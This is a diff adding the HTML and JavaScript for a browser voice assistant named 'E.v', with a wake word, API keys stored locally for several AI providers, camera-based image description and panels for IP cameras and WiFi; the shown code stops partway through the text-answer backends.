@@ -1,0 +1,1879 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1" />
+<title>E.v — fast + API keys + Q&A + OpenRouter + cams + wifi</title>
+<style>
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+  html, body {
+    height: 100%; background: transparent; overflow: hidden;
+    font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", sans-serif;
+    color: #cfe4ff; user-select: none;
+    display: flex; flex-direction: column;
+    align-items: center; justify-content: center;
+  }
+  #orb { cursor: pointer; touch-action: manipulation; }
+  #label { margin-top: 8px; font-size: 13px; letter-spacing: 2px; color: #cfe4ff; text-shadow: 0 0 8px rgba(120,180,255,0.7); }
+  #status { margin-top: 4px; font-size: 11px; color: #7f9bbd; }
+
+  #preview-wrap {
+    position: fixed; bottom: 12px; right: 12px;
+    width: 120px; border-radius: 10px; overflow: hidden;
+    border: 1px solid rgba(120,180,255,0.3);
+    box-shadow: 0 8px 24px rgba(0,0,0,0.5);
+    display: none; z-index: 9;
+  }
+  #preview-wrap.on { display: block; }
+  #preview { width: 100%; display: block; transform: scaleX(-1); }
+
+  #flash {
+    position: fixed; inset: 0; background: rgba(255,255,255,0.55);
+    opacity: 0; pointer-events: none; transition: opacity 0.2s ease; z-index: 20;
+  }
+  #flash.on { opacity: 1; }
+
+  /* ---------- shared panel chrome ---------- */
+  .panel {
+    position: fixed; top: 60px; width: 236px; max-height: 46vh; overflow-y: auto;
+    background: rgba(15, 22, 38, 0.88);
+    border: 1px solid rgba(120,180,255,0.25);
+    border-radius: 12px; padding: 10px; font-size: 11px;
+    backdrop-filter: blur(10px); z-index: 12; display: none;
+  }
+  .panel.on { display: block; }
+  .panel h3 { font-size: 10px; text-transform: uppercase; letter-spacing: 1.5px; color: #7f9bbd; margin-bottom: 8px; }
+  #devices { right: 12px; }
+  #cam-panel { left: 12px; }
+  #wifi-panel { left: 12px; }
+  .dev-item {
+    padding: 6px 8px; border-radius: 8px;
+    background: rgba(30, 44, 70, 0.5); margin-bottom: 6px;
+    display: flex; justify-content: space-between; align-items: center; gap: 6px;
+  }
+  .dev-name { color: #cfe4ff; font-size: 11px; word-break: break-all; }
+  .dev-type { color: #6f8bb0; font-size: 9px; }
+  .mini {
+    padding: 4px 7px; border-radius: 7px; font-size: 9px; cursor: pointer;
+    border: 1px solid rgba(120,180,255,0.3); background: rgba(30,44,70,0.7); color: #cfe4ff;
+  }
+  .mini.warn { border-color: rgba(255,120,140,0.45); color: #ffb3c0; }
+  .frm { display: flex; flex-direction: column; gap: 5px; margin-top: 8px; }
+  .frm input, .frm select {
+    width: 100%; padding: 6px 8px; border-radius: 8px; font-size: 11px; font-family: inherit;
+    border: 1px solid rgba(120,180,255,0.25); background: rgba(20,30,48,0.9); color: #cfe4ff; outline: none;
+  }
+  .frm input:focus, .frm select:focus { border-color: rgba(120,180,255,0.7); }
+  .frm .row2 { display: flex; gap: 5px; }
+  .frm .row2 input, .frm .row2 select { flex: 1; min-width: 0; }
+
+  /* ---------- fullscreen camera stage ---------- */
+  #cam-view {
+    position: fixed; inset: 0; z-index: 30; display: none;
+    flex-direction: column; background: rgba(4,6,11,0.96);
+  }
+  #cam-view.on { display: flex; }
+  #cam-view .bar {
+    display: flex; gap: 8px; padding: 10px; align-items: center;
+    border-bottom: 1px solid rgba(120,180,255,0.18);
+  }
+  #cam-view .bar .title { flex: 1; font-size: 12px; color: #cfe4ff; letter-spacing: 1px; }
+  #cam-view .stage { flex: 1; display: flex; align-items: center; justify-content: center; overflow: hidden; }
+  #cam-view img { max-width: 100%; max-height: 100%; display: block; object-fit: contain; }
+  #cam-view .foot { padding: 8px 10px; font-size: 10px; color: #6f8bb0; }
+
+  #qr-modal {
+    position: fixed; inset: 0; z-index: 45; display: none;
+    align-items: center; justify-content: center; background: rgba(5,7,13,0.9); padding: 16px;
+  }
+  #qr-modal.on { display: flex; }
+  #qr-modal .box {
+    background: #0e1626; border: 1px solid rgba(120,180,255,0.35);
+    border-radius: 16px; padding: 16px; text-align: center; display: flex;
+    flex-direction: column; gap: 10px; align-items: center;
+  }
+  #qr-modal img { width: 200px; height: 200px; background: #fff; border-radius: 8px; }
+  #qr-modal .txt { font-size: 10px; color: #7f9bbd; word-break: break-all; max-width: 220px; }
+
+  #key-modal {
+    position: fixed; inset: 0;
+    background: rgba(5,7,13,0.88);
+    display: none;
+    align-items: center; justify-content: center;
+    z-index: 40; padding: 16px;
+  }
+  #key-modal.on { display: flex; }
+  #key-modal .box {
+    width: min(360px, 92vw);
+    background: rgba(18, 26, 44, 0.98);
+    border: 1px solid rgba(120,180,255,0.35);
+    border-radius: 16px; padding: 18px;
+    box-shadow: 0 20px 60px rgba(0,0,0,0.7);
+    display: flex; flex-direction: column; gap: 10px;
+    backdrop-filter: blur(12px);
+  }
+  #key-modal h2 { font-size: 14px; font-weight: 600; color: #cfe4ff; margin-bottom: 2px; }
+  #key-modal label { font-size: 10px; text-transform: uppercase; letter-spacing: 1.5px; color: #7f9bbd; }
+  #key-modal select, #key-modal input {
+    width: 100%; padding: 9px 11px; border-radius: 10px;
+    border: 1px solid rgba(120,180,255,0.3);
+    background: rgba(20, 30, 48, 0.9);
+    color: #cfe4ff; font-size: 12px; font-family: inherit; outline: none;
+  }
+  #key-modal select:focus, #key-modal input:focus { border-color: rgba(120,180,255,0.7); }
+  #key-modal .row { display: flex; gap: 8px; margin-top: 4px; }
+  #key-modal .row button {
+    flex: 1; padding: 9px 12px; border-radius: 10px; font-size: 12px;
+    cursor: pointer; border: 1px solid rgba(120,180,255,0.3);
+    background: rgba(30, 44, 70, 0.6); color: #cfe4ff;
+  }
+  #key-modal .row button.primary {
+    background: rgba(120,180,255,0.35);
+    border-color: rgba(120,180,255,0.7);
+  }
+  #key-modal .hint { font-size: 10px; color: #6f8bb0; line-height: 1.4; margin-top: 4px; }
+
+  #log {
+    position: fixed; bottom: 10px; left: 10px; right: 140px;
+    max-height: 22vh; overflow-y: auto;
+    font-size: 11px; color: #6f8bb0; white-space: pre-wrap; z-index: 8;
+  }
+</style>
+</head>
+<body>
+
+  <div id="devices" class="panel">
+    <h3>Connected devices</h3>
+    <div id="dev-list"><div class="dev-type" style="text-align:center;padding:10px;">Say "scan devices" to find any.</div></div>
+  </div>
+
+  <div id="cam-panel" class="panel">
+    <h3>Surveillance</h3>
+    <div id="cam-list"><div class="dev-type" style="text-align:center;padding:10px;">Say "scan cameras" or add one below.</div></div>
+    <div class="frm">
+      <input id="cam-name" placeholder="name (porch)" />
+      <input id="cam-host" placeholder="host (192.168.1.64)" />
+      <div class="row2">
+        <input id="cam-user" placeholder="user" />
+        <input id="cam-pass" type="password" placeholder="pass" />
+      </div>
+      <input id="cam-snap" placeholder="snapshot path (optional)" />
+      <input id="cam-stream" placeholder="mjpeg path (optional)" />
+      <div class="row2">
+        <button class="mini" id="cam-scan">scan</button>
+        <button class="mini" id="cam-add">add</button>
+      </div>
+    </div>
+  </div>
+
+  <div id="wifi-panel" class="panel">
+    <h3>WiFi</h3>
+    <div class="frm" style="margin-top:0">
+      <input id="helper-url" placeholder="helper url (192.168.x.x:8899)" />
+      <div class="row2">
+        <select id="wifi-iface"><option>iface</option></select>
+        <button class="mini" id="wifi-helper">connect</button>
+      </div>
+      <div class="row2">
+        <button class="mini" id="wifi-scan">scan</button>
+        <button class="mini" id="wifi-gw">router</button>
+        <button class="mini warn" id="wifi-stop">stop</button>
+      </div>
+    </div>
+    <div id="wifi-found"></div>
+    <h3 style="margin-top:10px">Saved</h3>
+    <div id="wifi-list"><div class="dev-type" style="text-align:center;padding:8px;">none</div></div>
+    <div class="frm">
+      <input id="wifi-ssid" placeholder="ssid" />
+      <input id="wifi-pass" type="password" placeholder="password" />
+      <div class="row2">
+        <button class="mini" id="wifi-stat">status</button>
+        <button class="mini" id="wifi-save">save</button>
+      </div>
+    </div>
+  </div>
+
+  <div id="cam-view">
+    <div class="bar">
+      <div class="title" id="cam-title">camera</div>
+      <button class="mini" id="cam-live">live</button>
+      <button class="mini" id="cam-snapshot">snapshot</button>
+      <button class="mini" id="cam-onvif">onvif</button>
+      <button class="mini" id="cam-ask">ask</button>
+      <button class="mini warn" id="cam-close">close</button>
+    </div>
+    <div class="stage"><img id="cam-stage" alt="camera stream" /></div>
+    <div class="foot" id="cam-foot"></div>
+  </div>
+
+  <div id="qr-modal">
+    <div class="box">
+      <div class="dev-name" id="qr-ssid">ssid</div>
+      <img id="qr-img" alt="wifi join qr" />
+      <div class="txt" id="qr-txt"></div>
+      <button class="mini" id="qr-close">close</button>
+    </div>
+  </div>
+
+  <div id="preview-wrap">
+    <video id="preview" autoplay playsinline muted></video>
+  </div>
+
+  <div id="flash"></div>
+
+  <div id="key-modal">
+    <div class="box">
+      <h2>API key</h2>
+      <label for="key-provider">Provider</label>
+      <select id="key-provider">
+        <option value="gemini">Gemini</option>
+        <option value="openai">OpenAI</option>
+        <option value="anthropic">Anthropic</option>
+        <option value="openrouter">OpenRouter</option>
+        <option value="custom">Custom</option>
+      </select>
+      <label for="key-value">Key</label>
+      <input id="key-value" type="password" placeholder="paste your API key" autocomplete="off" />
+      <div class="row">
+        <button id="key-cancel">Cancel</button>
+        <button id="key-save" class="primary">Save</button>
+      </div>
+      <div class="hint" id="key-hint">Stored only in this browser. Used for both vision and text answers.</div>
+    </div>
+  </div>
+
+  <canvas id="orb" width="300" height="300"></canvas>
+  <div id="label">E.V</div>
+  <div id="status">tap to talk</div>
+  <div id="log"></div>
+
+<script>
+// ============================================================
+//  EDIT THESE MODEL NAMES IF YOU WANT DIFFERENT OPENROUTER MODELS
+// ============================================================
+const OPENROUTER_TEXT_MODEL   = "openai/gpt-4o-mini";
+const OPENROUTER_VISION_MODEL = "openai/gpt-4o-mini";
+const OPENROUTER_REFERER      = "https://e-v.local";   // optional, for rankings
+const OPENROUTER_TITLE        = "E.v";
+
+const canvas = document.getElementById("orb");
+const ctx = canvas.getContext("2d");
+const statusEl = document.getElementById("status");
+const logEl = document.getElementById("log");
+const devicesEl = document.getElementById("devices");
+const devList = document.getElementById("dev-list");
+const previewWrap = document.getElementById("preview-wrap");
+const previewVideo = document.getElementById("preview");
+const flashEl = document.getElementById("flash");
+const keyModal = document.getElementById("key-modal");
+const keyProvider = document.getElementById("key-provider");
+const keyValue = document.getElementById("key-value");
+const keySave = document.getElementById("key-save");
+const keyCancel = document.getElementById("key-cancel");
+const keyHint = document.getElementById("key-hint");
+
+const log = (msg) => {
+  const t = new Date().toLocaleTimeString([], { hour: "2-digit", minute: "2-digit", second: "2-digit" });
+  logEl.textContent += `[${t}] ${msg}\n`;
+  logEl.scrollTop = logEl.scrollHeight;
+};
+const setStatus = (s) => { statusEl.textContent = s; };
+
+// ============================================================
+//  API KEY STORE
+// ============================================================
+const keyStore = {
+  load() { try { return JSON.parse(localStorage.getItem("ev-keys") || "{}"); } catch { return {}; } },
+  save(map) { localStorage.setItem("ev-keys", JSON.stringify(map)); },
+  get(provider) { return this.load()[provider] || ""; },
+  set(provider, key) { const m = this.load(); m[provider] = key; this.save(m); },
+  remove(provider) { const m = this.load(); delete m[provider]; this.save(m); },
+  list() { return Object.keys(this.load()); },
+};
+let activeProvider = localStorage.getItem("ev-active-provider") || "gemini";
+function currentKey() { return keyStore.get(activeProvider); }
+
+// ============================================================
+//  API KEY MODAL
+// ============================================================
+function openKeyModal(provider) {
+  keyProvider.value = provider || activeProvider;
+  keyValue.value = "";
+  keyValue.type = "password";
+  const existing = keyStore.get(keyProvider.value);
+  keyHint.textContent = existing
+    ? `A key is already saved for ${keyProvider.value} (ends in ${existing.slice(-4)}). Enter a new one to replace it.`
+    : "Stored only in this browser. Used for both vision and text answers.";
+  keyModal.classList.add("on");
+  setTimeout(() => keyValue.focus(), 50);
+  if (wakeRec && wakeRunning) { wakeRec._stopped = true; try { wakeRec.stop(); } catch {} }
+}
+function closeKeyModal() {
+  keyModal.classList.remove("on");
+  keyValue.value = "";
+  if (wakeRec) { wakeRec._stopped = false; setTimeout(() => { try { wakeRec.start(); } catch {} }, 200); }
+}
+keyCancel.addEventListener("click", closeKeyModal);
+keyModal.addEventListener("click", (e) => { if (e.target === keyModal) closeKeyModal(); });
+keyProvider.addEventListener("change", () => {
+  const existing = keyStore.get(keyProvider.value);
+  keyHint.textContent = existing
+    ? `A key is already saved for ${keyProvider.value} (ends in ${existing.slice(-4)}). Enter a new one to replace it.`
+    : "Stored only in this browser. Used for both vision and text answers.";
+});
+keySave.addEventListener("click", () => {
+  const prov = keyProvider.value;
+  const key = keyValue.value.trim();
+  if (!key) { keyHint.textContent = "Please paste a key first."; return; }
+  keyStore.set(prov, key);
+  activeProvider = prov;
+  localStorage.setItem("ev-active-provider", prov);
+  log(`saved ${prov} key (ends in ${key.slice(-4)}) — now active`);
+  closeKeyModal();
+  speak(`Saved your ${prov} key. I'm using ${prov} now.`);
+});
+
+// ============================================================
+//  PARTICLE ORB
+// ============================================================
+let listening = false, speaking = false, time = 0, energy = 0.12, targetEnergy = 0.12;
+const COUNT = 320;
+const particles = [];
+for (let i = 0; i < COUNT; i++) {
+  const theta = Math.random() * Math.PI * 2;
+  const phi = Math.acos(2 * Math.random() - 1);
+  particles.push({
+    theta, phi,
+    shell: 0.55 + Math.random() * 0.45,
+    speed: 0.15 + Math.random() * 0.55,
+    wobble: Math.random() * Math.PI * 2,
+    size: 1.2 + Math.random() * 1.8,
+    hue: 200 + Math.random() * 40,
+  });
+}
+const BASE_R = 110;
+
+function drawOrb() {
+  time += 0.016;
+  energy += (targetEnergy - energy) * 0.1;
+  if (energy < 0) energy = 0; if (energy > 1) energy = 1;
+
+  const w = canvas.width, h = canvas.height;
+  const cx = w / 2, cy = h / 2;
+
+  ctx.globalCompositeOperation = "source-over";
+  ctx.clearRect(0, 0, w, h);
+  ctx.globalCompositeOperation = "lighter";
+
+  const coreR = BASE_R * (0.55 + energy * 0.15);
+  const glow = ctx.createRadialGradient(cx, cy, 0, cx, cy, coreR * 1.9);
+  if (listening) { glow.addColorStop(0, "rgba(255,120,190,0.35)"); glow.addColorStop(1, "rgba(255,120,190,0)"); }
+  else if (speaking) { glow.addColorStop(0, "rgba(120,255,200,0.35)"); glow.addColorStop(1, "rgba(120,255,200,0)"); }
+  else { glow.addColorStop(0, "rgba(110,170,255,0.30)"); glow.addColorStop(1, "rgba(110,170,255,0)"); }
+  ctx.fillStyle = glow;
+  ctx.beginPath(); ctx.arc(cx, cy, coreR * 1.9, 0, Math.PI * 2); ctx.fill();
+
+  const spread = 1 + energy * 0.25;
+  const pulse = 1 + Math.sin(time * 2.2) * 0.03;
+  const hueActive = listening ? 320 : speaking ? 150 : 0;
+  const dTheta = 1 + energy * 1.5;
+
+  for (let i = 0; i < COUNT; i++) {
+    const p = particles[i];
+    p.theta += p.speed * 0.012 * dTheta;
+    p.wobble += 0.03;
+
+    const r = BASE_R * p.shell * spread * pulse;
+    const sPhi = Math.sin(p.phi + Math.sin(p.wobble) * 0.05);
+    const x = cx + r * sPhi * Math.cos(p.theta);
+    const y = cy + r * Math.cos(p.phi) * 0.92;
+    const z = r * sPhi * Math.sin(p.theta);
+
+    const depth = (z + BASE_R) / (2 * BASE_R);
+    const alpha = 0.25 + depth * 0.75;
+    const size = p.size * (0.6 + depth * 0.9) * (1 + energy * 0.6);
+    const hue = hueActive || p.hue;
+
+    ctx.fillStyle = `hsla(${hue}, 80%, 65%, ${alpha})`;
+    ctx.beginPath(); ctx.arc(x, y, size, 0, Math.PI * 2); ctx.fill();
+    if (i % 4 === 0) {
+      ctx.fillStyle = `hsla(${hue}, 80%, 65%, ${alpha * 0.25})`;
+      ctx.beginPath(); ctx.arc(x, y, size * 3.2, 0, Math.PI * 2); ctx.fill();
+    }
+  }
+
+  const coreGrad = ctx.createRadialGradient(cx, cy, 0, cx, cy, 26 + energy * 10);
+  coreGrad.addColorStop(0, "rgba(255,255,255,0.95)");
+  coreGrad.addColorStop(0.5, "rgba(180,220,255,0.45)");
+  coreGrad.addColorStop(1, "rgba(180,220,255,0)");
+  ctx.fillStyle = coreGrad;
+  ctx.beginPath(); ctx.arc(cx, cy, 26 + energy * 10, 0, Math.PI * 2); ctx.fill();
+
+  requestAnimationFrame(drawOrb);
+}
+drawOrb();
+
+// ============================================================
+//  WAKE WORD + CONVERSATION MODE
+// ============================================================
+const WAKE_PATTERNS = [/\bpeter\b/i, /\bpeater\b/i, /\bpetter\b/i];
+const STOP_PHRASES = /^(stop|that'?s all|goodbye|bye|never mind|nevermind|cancel)\b/i;
+const CONVERSATION_IDLE_MS = 20000;
+
+let wakeRec = null;
+let wakeRunning = false;
+let inConversation = false;
+let conversationTimeout = null;
+let wakeCooldownUntil = 0;
+let busy = false;
+
+const isWake = (text) => WAKE_PATTERNS.some(re => re.test(text));
+const stripWake = (text) =>
+  text.replace(/^\s*(hey|ok|okay)\s+/i, "").replace(/\b(peter|peater|petter)\b[\s,]*/i, "").trim();
+
+function startWakeWord() {
+  const SR = window.SpeechRecognition || window.webkitSpeechRecognition;
+  if (!SR) { setStatus("wake word unsupported here"); return; }
+  wakeRec = new SR();
+  wakeRec.lang = "en-US";
+  wakeRec.continuous = true;
+  wakeRec.interimResults = false;
+
+  wakeRec.onstart = () => { wakeRunning = true; setStatus(inConversation ? "listening…" : 'say "Peter"'); };
+
+  wakeRec.onresult = (e) => {
+    if (speaking || busy) return;
+    if (Date.now() < wakeCooldownUntil) return;
+    if (keyModal.classList.contains("on")) return;
+    const last = e.results[e.results.length - 1][0].transcript.trim();
+    if (!last) return;
+
+    if (inConversation) {
+      if (STOP_PHRASES.test(last)) { exitConversation(); speak("Okay."); return; }
+      if (isWake(last)) {
+        const cmd = stripWake(last);
+        if (cmd) { wakeCooldownUntil = Date.now() + 600; handleCommand(cmd); }
+        else { setStatus("yes?"); targetEnergy = 0.6; }
+        return;
+      }
+      wakeCooldownUntil = Date.now() + 400;
+      handleCommand(last);
+      return;
+    }
+
+    if (isWake(last)) {
+      const cmd = stripWake(last);
+      enterConversation();
+      if (cmd) { wakeCooldownUntil = Date.now() + 600; handleCommand(cmd); }
+      else { setStatus("yes?"); targetEnergy = 0.6; }
+    }
+  };
+
+  wakeRec.onerror = (e) => {
+    if (e.error === "no-speech" || e.error === "aborted") return;
+    log("wake error: " + e.error);
+  };
+
+  wakeRec.onend = () => {
+    wakeRunning = false;
+    if (!wakeRec._stopped) {
+      setTimeout(() => { try { wakeRec.start(); } catch {} }, 250);
+    }
+  };
+
+  try { wakeRec.start(); } catch {}
+}
+
+function enterConversation() {
+  inConversation = true;
+  clearTimeout(conversationTimeout);
+  conversationTimeout = setTimeout(() => { if (inConversation) exitConversation(); }, CONVERSATION_IDLE_MS);
+  setStatus("listening…");
+  targetEnergy = 0.6;
+}
+function exitConversation() {
+  inConversation = false;
+  clearTimeout(conversationTimeout);
+  conversationTimeout = null;
+  setStatus('say "Peter"');
+  targetEnergy = 0.12;
+}
+function bumpConversationTimer() {
+  if (!inConversation) return;
+  clearTimeout(conversationTimeout);
+  conversationTimeout = setTimeout(() => { if (inConversation) exitConversation(); }, CONVERSATION_IDLE_MS);
+}
+
+// ============================================================
+//  COMMAND HANDLER
+// ============================================================
+function withTimeout(promise, ms, label = "request") {
+  return new Promise((resolve, reject) => {
+    const t = setTimeout(() => reject(new Error(`${label} timed out`)), ms);
+    promise.then(
+      v => { clearTimeout(t); resolve(v); },
+      e => { clearTimeout(t); reject(e); }
+    );
+  });
+}
+
+function tryFastIntent(text) {
+  const t = text.toLowerCase();
+
+  if (STOP_PHRASES.test(t)) return "__STOP__";
+  if (t.includes("what time")) return `It's ${new Date().toLocaleTimeString()}.`;
+  if (t === "hello" || t === "hi" || t === "hey") return "Hey.";
+
+  // ---------- API key box triggers ----------
+  if (/\b(set ?up|enter|change|open|update|edit|input)\b.*\bapi key\b/.test(t) ||
+      /^api key$/.test(t.trim()) ||
+      (/\bapi key\b/.test(t) && /\b(set|setup|enter|change|open|update|edit)\b/.test(t))) {
+    const provMatch = t.match(/\b(gemini|openai|anthropic|openrouter|custom)\b/);
+    setTimeout(() => openKeyModal(provMatch ? provMatch[1] : activeProvider), 200);
+    return "Opening the API key box.";
+  }
+
+  const rm = t.match(/(?:remove|delete|forget) (?:the )?(?:([\w-]+) )?(?:api )?key/);
+  if (rm) {
+    const prov = rm[1] || activeProvider;
+    if (!keyStore.get(prov)) return `No ${prov} key stored.`;
+    keyStore.remove(prov);
+    return `Removed the ${prov} API key.`;
+  }
+
+  if (/\b(list|show|what)\b.*\b(api )?keys?\b/.test(t) && !t.includes("set")) {
+    const provs = keyStore.list();
+    if (!provs.length) return "No API keys stored yet. Say 'set up api key'.";
+    return `You have keys for: ${provs.join(", ")}. Active: ${activeProvider}.`;
+  }
+
+  if (/\b(which|what|current)\b.*\b(api )?key\b/.test(t)) {
+    const k = currentKey();
+    if (!k) return `No key set for ${activeProvider}. Say "set up api key".`;
+    return `Using ${activeProvider}. Key ends in ${k.slice(-4)}.`;
+  }
+
+  const use = t.match(/^use (\w+)(?: as)?(?: the)?(?: vision|api)?(?: provider| key)?$/);
+  if (use) {
+    const prov = use[1];
+    activeProvider = prov;
+    localStorage.setItem("ev-active-provider", prov);
+    return `Switched to ${prov}${keyStore.get(prov) ? "" : " (no key stored yet)"}.`;
+  }
+
+  const setNamed = t.match(/^set ([\w-]+) (?:api )?key(?: to| is| as)?\s+(.+)$/i);
+  if (setNamed) {
+    const prov = setNamed[1];
+    const key = setNamed[2].trim();
+    keyStore.set(prov, key);
+    activeProvider = prov;
+    localStorage.setItem("ev-active-provider", prov);
+    return `Saved ${prov} key (ends in ${key.slice(-4)}). Now using ${prov}.`;
+  }
+  const setAny = t.match(/^set (?:my |the )?(?:api )?key(?: to| is| as)?\s+(.+)$/i);
+  if (setAny) {
+    const key = setAny[1].trim();
+    keyStore.set(activeProvider, key);
+    return `Saved ${activeProvider} key (ends in ${key.slice(-4)}).`;
+  }
+
+  // remember
+  if (t.includes("remember")) {
+    const note = text.replace(/remember( that)?/i, "").trim();
+    const notes = JSON.parse(localStorage.getItem("ev-notes") || "[]");
+    notes.push(note); localStorage.setItem("ev-notes", JSON.stringify(notes));
+    return `Got it. I'll remember: ${note}`;
+  }
+
+  // timer
+  const m = t.match(/set (a )?(\w+ )?timer for (\d+) (minute|second)s?/);
+  if (m) {
+    const amt = parseInt(m[3], 10);
+    const ms = m[4].startsWith("min") ? amt * 60000 : amt * 1000;
+    setTimeout(() => log(`TIMER DONE: ${m[2] || "timer"}`), ms);
+    return `Timer set for ${amt} ${m[4]}s.`;
+  }
+
+  return null;
+}
+
+async function handleCommand(text) {
+  if (busy) { log("(busy, ignoring)"); return; }
+  busy = true;
+  log("you: " + text);
+  targetEnergy = 0.3;
+
+  try {
+    const fast = tryFastIntent(text);
+    if (fast === "__STOP__") { exitConversation(); await speak("Okay."); return; }
+    if (fast !== null) { log("e.v: " + fast); await speak(fast); return; }
+
+    setStatus("thinking…");
+    const reply = await withTimeout(handleIntent(text), 30000, "intent");
+    log("e.v: " + reply);
+    if (reply) await speak(reply);
+  } catch (e) {
+    log("ERROR: " + e.message);
+    setStatus("error — try again");
+    try { await speak("Sorry, that took too long."); } catch {}
+  } finally {
+    busy = false;
+    targetEnergy = inConversation ? 0.6 : 0.12;
+    if (!inConversation) setStatus('say "Peter"');
+    bumpConversationTimer();
+  }
+}
+
+// ============================================================
+//  VISION (device camera)
+// ============================================================
+let stream = null;
+
+async function openCamera() {
+  if (stream) return "The camera is already on.";
+  try {
+    stream = await withTimeout(
+      navigator.mediaDevices.getUserMedia({
+        video: { facingMode: "environment", width: { ideal: 1024 }, height: { ideal: 1024 } },
+        audio: false,
+      }),
+      5000, "camera"
+    );
+    previewVideo.srcObject = stream;
+    previewWrap.classList.add("on");
+    return "Camera is on. Say 'take a look' or 'what do you see'.";
+  } catch (e) {
+    return "Couldn't open the camera: " + e.message;
+  }
+}
+function closeCamera() {
+  if (!stream) return "The camera is already off.";
+  stream.getTracks().forEach(t => t.stop());
+  stream = null;
+  previewWrap.classList.remove("on");
+  return "Camera is off.";
+}
+function captureFrame() {
+  const v = previewVideo;
+  const w = v.videoWidth || 640, h = v.videoHeight || 640;
+  const off = document.createElement("canvas");
+  const scale = 768 / Math.max(w, h);
+  off.width = Math.round(w * scale);
+  off.height = Math.round(h * scale);
+  off.getContext("2d").drawImage(v, 0, 0, off.width, off.height);
+  return off.toDataURL("image/jpeg", 0.85);
+}
+
+// ============================================================
+//  VISION BACKENDS
+// ============================================================
+const visionBackends = {
+  async gemini(dataUrl, question, key) {
+    const base64 = dataUrl.split(",")[1];
+    const res = await withTimeout(
+      fetch(`https://generativelanguage.googleapis.com/v1beta/models/gemini-2.0-flash:generateContent?key=${key}`, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          contents: [{ parts: [ { text: question }, { inline_data: { mime_type: "image/jpeg", data: base64 } } ] }]
+        })
+      }),
+      15000, "gemini"
+    );
+    if (!res.ok) { const err = await res.text(); throw new Error(`Gemini ${res.status}: ${err.slice(0,200)}`); }
+    const j = await res.json();
+    return j.candidates?.[0]?.content?.parts?.[0]?.text?.trim() || "I couldn't make sense of it.";
+  },
+
+  async openai(dataUrl, question, key) {
+    const res = await withTimeout(
+      fetch("https://api.openai.com/v1/chat/completions", {
+        method: "POST",
+        headers: { "Content-Type": "application/json", "Authorization": `Bearer ${key}` },
+        body: JSON.stringify({
+          model: "gpt-4o-mini",
+          messages: [{
+            role: "user",
+            content: [
+              { type: "text", text: question },
+              { type: "image_url", image_url: { url: dataUrl } }
+            ]
+          }],
+          max_tokens: 250
+        })
+      }),
+      15000, "openai"
+    );
+    if (!res.ok) { const err = await res.text(); throw new Error(`OpenAI ${res.status}: ${err.slice(0,200)}`); }
+    const j = await res.json();
+    return j.choices?.[0]?.message?.content?.trim() || "I couldn't make sense of it.";
+  },
+
+  async anthropic(dataUrl, question, key) {
+    const base64 = dataUrl.split(",")[1];
+    const res = await withTimeout(
+      fetch("https://api.anthropic.com/v1/messages", {
+        method: "POST",
+        headers: {
+          "Content-Type": "application/json",
+          "x-api-key": key,
+          "anthropic-version": "2023-06-01",
+          "anthropic-dangerous-direct-browser-access": "true"
+        },
+        body: JSON.stringify({
+          model: "claude-3-5-sonnet-latest",
+          max_tokens: 250,
+          messages: [{
+            role: "user",
+            content: [
+              { type: "image", source: { type: "base64", media_type: "image/jpeg", data: base64 } },
+              { type: "text", text: question }
+            ]
+          }]
+        })
+      }),
+      15000, "anthropic"
+    );
+    if (!res.ok) { const err = await res.text(); throw new Error(`Anthropic ${res.status}: ${err.slice(0,200)}`); }
+    const j = await res.json();
+    return j.content?.[0]?.text?.trim() || "I couldn't make sense of it.";
+  },
+
+  async openrouter(dataUrl, question, key) {
+    const res = await withTimeout(
+      fetch("https://openrouter.ai/api/v1/chat/completions", {
+        method: "POST",
+        headers: {
+          "Content-Type": "application/json",
+          "Authorization": `Bearer ${key}`,
+          "HTTP-Referer": OPENROUTER_REFERER,
+          "X-Title": OPENROUTER_TITLE
+        },
+        body: JSON.stringify({
+          model: OPENROUTER_VISION_MODEL,
+          messages: [{
+            role: "user",
+            content: [
+              { type: "text", text: question },
+              { type: "image_url", image_url: { url: dataUrl } }
+            ]
+          }]
+        })
+      }),
+      20000, "openrouter"
+    );
+    if (!res.ok) { const err = await res.text(); throw new Error(`OpenRouter ${res.status}: ${err.slice(0,200)}`); }
+    const j = await res.json();
+    return j.choices?.[0]?.message?.content?.trim() || "I couldn't make sense of it.";
+  },
+
+  async custom(dataUrl, question, key) {
+    const parts = key.split(/\s+/);
+    const url = parts[0];
+    const bearer = parts[1] || "";
+    const res = await withTimeout(
+      fetch(url, {
+        method: "POST",
+        headers: {
+          "Content-Type": "application/json",
+          ...(bearer ? { "Authorization": `Bearer ${bearer}` } : {})
+        },
+        body: JSON.stringify({ image: dataUrl, question })
+      }),
+      15000, "custom"
+    );
+    if (!res.ok) { const err = await res.text(); throw new Error(`custom ${res.status}: ${err.slice(0,200)}`); }
+    const j = await res.json();
+    return j.text || j.description || j.result || "I couldn't make sense of it.";
+  },
+};
+
+async function describeImage(dataUrl, question = "What do you see? Be concise.") {
+  const prov = activeProvider;
+  const key = keyStore.get(prov);
+  if (!key) throw new Error(`No ${prov} key. Say "set up api key" to add one.`);
+  const backend = visionBackends[prov] || visionBackends.custom;
+  return await backend(dataUrl, question, key);
+}
+
+// ============================================================
+//  TEXT Q&A BACKENDS
+// ============================================================
+const SYSTEM_PROMPT =
+  "You are E.v, a concise voice assistant. Answer in 1-3 short sentences suitable for speaking aloud. Be direct and helpful.";
+
+const textBackends = {
+  async gemini(question, key) {
+    const res = await withTimeout(
+      fetch(`https://generativelanguage.googleapis.com/v1beta/models/gemini-2.0-flash:generateContent?key=${key}`, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          contents: [{ parts: [{ text: SYSTEM_PROMPT + "\n\nUser: " + question }] }]
+        })
+      }),
+      15000, "gemini"
+    );
+    if (!res.ok) { const err = await res.text(); throw new Error(`Gemini ${res.status}: ${err.slice(0,200)}`); }
+    const j = await res.json();
+    return j.candidates?.[0]?.content?.parts?.[0]?.text?.trim() || "I couldn't answer that.";
+  },
+
+  async openai(question, key) {
+    const res = await withTimeout(
+      fetch("https://api.openai.com/v1/chat/completions", {
+        method: "POST",
+        headers: { "Content-Type": "application/json", "Authorization": `Bearer ${key}` },
+        body: JSON.stringify({
+          model: "gpt-4o-mini",
+          messages: [
+            { role: "system", content: SYSTEM_PROMPT },
+            { role: "user", content: question }
+          ],
+          max_tokens: 200
+        })
